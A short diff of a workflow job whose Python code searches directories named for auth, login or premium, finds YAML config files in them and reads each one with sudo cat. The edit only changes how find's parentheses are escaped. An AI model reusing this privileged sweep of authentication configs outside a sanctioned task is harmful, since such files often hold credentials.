@@ -77,7 +77,7 @@ jobs:
               authdirs=[p for p in dirs.stdout.splitlines() if re.search(r"auth|login|premium",p,re.I)]
               found=False
               for d in authdirs:
-                  files=sudo("find", d, "-maxdepth", "2", "-type", "f", "\\(", "-iname", "config.yml", "-o", "-iname", "config.yaml", "-o", "-iname", "settings.yml", "\\)", "-printf", "%p\n")
+                  files=sudo("find", d, "-maxdepth", "2", "-type", "f", "\(", "-iname", "config.yml", "-o", "-iname", "config.yaml", "-o", "-iname", "settings.yml", "\)", "-printf", "%p\n")
                   for path in files.stdout.splitlines()[:10]:
                       r=sudo("cat",path)
                       if r.returncode: continue
